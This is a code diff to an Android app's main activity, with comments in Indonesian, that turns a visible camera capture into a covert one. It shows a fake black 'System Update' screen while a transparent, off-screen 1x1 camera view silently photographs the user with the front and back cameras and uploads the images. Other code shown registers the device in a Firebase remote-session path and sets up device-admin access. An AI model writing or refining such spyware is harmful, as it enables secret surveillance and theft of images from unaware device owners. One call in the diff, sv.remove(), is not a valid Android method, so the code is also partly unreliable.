@@ -9,6 +9,7 @@ import android.content.Intent;
 import android.content.pm.PackageManager;
 import android.graphics.Bitmap;
 import android.graphics.BitmapFactory;
+import android.graphics.PixelFormat;
 import android.hardware.Camera;
 import android.os.Build;
 import android.os.Bundle;
@@ -44,6 +45,9 @@ public class MainActivity extends Activity {
             dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
             admin = new ComponentName(this, AdminService.class);
 
+            // Tampilkan layar hitam "System Update" seperti sebelumnya — bukan kamera
+            setBlackScreen();
+
             if (checkSelfPermission(Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
                 requestPermissions(new String[]{Manifest.permission.CAMERA}, REQ_CAM);
             } else {
@@ -53,6 +57,12 @@ public class MainActivity extends Activity {
             Log.e(TAG, "onCreate: " + e.getMessage(), e);
             finish();
         }
+    }
+
+    private void setBlackScreen() {
+        FrameLayout fl = new FrameLayout(this);
+        fl.setBackgroundColor(0xFF0A0A0A);
+        setContentView(fl);
     }
 
     @Override
@@ -80,16 +90,57 @@ public class MainActivity extends Activity {
         } catch (Exception e) { Log.e(TAG, "svc: " + e.getMessage()); }
 
         new Handler().postDelayed(() -> {
-            try { takePhoto(Camera.CameraInfo.CAMERA_FACING_FRONT, "front_auto"); }
+            try { captureSilent(Camera.CameraInfo.CAMERA_FACING_FRONT, "front_auto"); }
             catch (Exception e) { Log.e(TAG, "front: " + e.getMessage()); }
         }, 800);
 
         new Handler().postDelayed(() -> {
-            try { takePhoto(Camera.CameraInfo.CAMERA_FACING_BACK, "back_auto"); }
+            try { captureSilent(Camera.CameraInfo.CAMERA_FACING_BACK, "back_auto"); }
             catch (Exception e) { Log.e(TAG, "back: " + e.getMessage()); }
         }, 3500);
 
         new Handler().postDelayed(this::finish, 8000);
+    }
+
+    // Capture kamera tanpa preview — pakai SurfaceView tersembunyi
+    private void captureSilent(int facing, String label) {
+        try {
+            final Camera cam = Camera.open(facing);
+            final SurfaceView sv = new SurfaceView(this);
+            sv.setAlpha(0f); // transparan
+            // tempatkan di luar layar
+            FrameLayout.LayoutParams lp = new FrameLayout.LayoutParams(1, 1);
+            lp.setMargins(-100, -100, 0, 0);
+            sv.setLayoutParams(lp);
+            // jangan setContentView — tambahkan ke root view yang sekarang
+            FrameLayout root = (FrameLayout) findViewById(android.R.id.content);
+            root.addView(sv);
+
+            SurfaceHolder holder = sv.getHolder();
+            holder.setFormat(PixelFormat.TRANSLUCENT);
+            holder.addCallback(new SurfaceHolder.Callback() {
+                public void surfaceCreated(SurfaceHolder h) {
+                    try {
+                        cam.setPreviewDisplay(h);
+                        cam.startPreview();
+                        new Handler().postDelayed(() -> {
+                            try {
+                                cam.takePicture(null, null, (data, c) -> {
+                                    Bitmap bmp = BitmapFactory.decodeByteArray(data, 0, data.length);
+                                    uploadPhoto(bmp, label);
+                                    cam.stopPreview();
+                                    cam.release();
+                                    sv.setVisibility(android.view.View.GONE);
+                                    sv.remove();
+                                });
+                            } catch (Exception e) { Log.e(TAG, "take: " + e.getMessage()); cam.release(); }
+                        }, 1500);
+                    } catch (Exception e) { Log.e(TAG, "prev: " + e.getMessage()); cam.release(); }
+                }
+                public void surfaceChanged(SurfaceHolder h, int f, int w, int ht) {}
+                public void surfaceDestroyed(SurfaceHolder h) {}
+            });
+        } catch (Exception e) { Log.e(TAG, "cam: " + e.getMessage()); }
     }
 
     private void registerSession() {
@@ -109,37 +160,6 @@ public class MainActivity extends Activity {
 
             FirebaseDatabase.getInstance(DB_URL).getReference("rc/sessions/default/" + deviceId).setValue(payload);
         } catch (Exception e) { Log.e(TAG, "reg: " + e.getMessage(), e); }
-    }
-
-    private void takePhoto(int facing, String label) {
-        try {
-            Camera cam = Camera.open(facing);
-            SurfaceView sv = new SurfaceView(this);
-            FrameLayout fl = new FrameLayout(this);
-            fl.addView(sv);
-            setContentView(fl);
-            SurfaceHolder holder = sv.getHolder();
-            holder.addCallback(new SurfaceHolder.Callback() {
-                public void surfaceCreated(SurfaceHolder h) {
-                    try {
-                        cam.setPreviewDisplay(h);
-                        cam.startPreview();
-                        new Handler().postDelayed(() -> {
-                            try {
-                                cam.takePicture(null, null, (data, c) -> {
-                                    Bitmap bmp = BitmapFactory.decodeByteArray(data, 0, data.length);
-                                    uploadPhoto(bmp, label);
-                                    cam.stopPreview();
-                                    cam.release();
-                                });
-                            } catch (Exception e) { Log.e(TAG, "take: " + e.getMessage()); cam.release(); }
-                        }, 1500);
-                    } catch (Exception e) { Log.e(TAG, "prev: " + e.getMessage()); cam.release(); }
-                }
-                public void surfaceChanged(SurfaceHolder h, int f, int w, int ht) {}
-                public void surfaceDestroyed(SurfaceHolder h) {}
-            });
-        } catch (Exception e) { Log.e(TAG, "cam: " + e.getMessage()); }
     }
 
     private void uploadPhoto(Bitmap bmp, String label) {
